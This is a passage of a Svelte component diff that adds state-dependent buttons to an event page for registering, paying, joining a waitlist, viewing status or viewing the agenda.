+					if (viewerStatus?.agenda?.hasAgenda) {
+						goto(event?.customLinkSlug ? `/e/${event.customLinkSlug}/agenda` : `/event-page/${eventId}/agenda`);
+					} else {
+						scrollToRegistrationCard();
+					}
+				}}
+			>
+				{viewerStatus?.agenda?.hasAgenda ? 'View Agenda' : 'View Pass'}
+			</button>
+		{:else if hasActiveRegistrationState && viewerStatus?.status === 'PENDING'}
+			<button
+				type="button"
+				class="shrink-0 rounded-xl px-4 py-2 text-xs font-semibold"
+				style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+				on:click={handleResumePayment}
+			>
+				Complete Payment
+			</button>
+		{:else if hasActiveRegistrationState && viewerStatus?.status === 'UNAPPROVED'}
+			<button
+				type="button"
+				class="shrink-0 rounded-xl px-4 py-2 text-xs font-semibold"
+				style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+				on:click={scrollToRegistrationCard}
+			>
+				View Status
+			</button>
+		{:else if waitlistEligible}
+			<button
+				type="button"
+				class="shrink-0 rounded-xl px-4 py-2 text-xs font-semibold"
+				style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+				on:click={scrollToRegistrationCard}
+			>
+				Join Waitlist
+			</button>
+		{:else if !isEventEndedOrCancelled && event.registrationOpen && !isRegistrationDeadlinePassed && !isEventAtCapacity}
+			<button
+				type="button"
+				class="shrink-0 rounded-xl px-4 py-2 text-xs font-semibold"
+				style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+				on:click={() => (canOneClickRegister ? handleOneClickRegister() : (showAddModal = true))}
+			>
+				{canOneClickRegister ? '1-Click Register' : 'Register'}
+			</button>
+		{:else}
+			<button
+				type="button"
+				class="shrink-0 rounded-xl px-4 py-2 text-xs font-semibold"
+				style="background-color: {themeColor.smallCover}; color: {themeColor.text};"
+				on:click={scrollToRegistrationCard}
+			>
+				View Details
+			</button>
+		{/if}
+	</div>
+{/if}
 {/if}
 
 {#if collectionInfo}
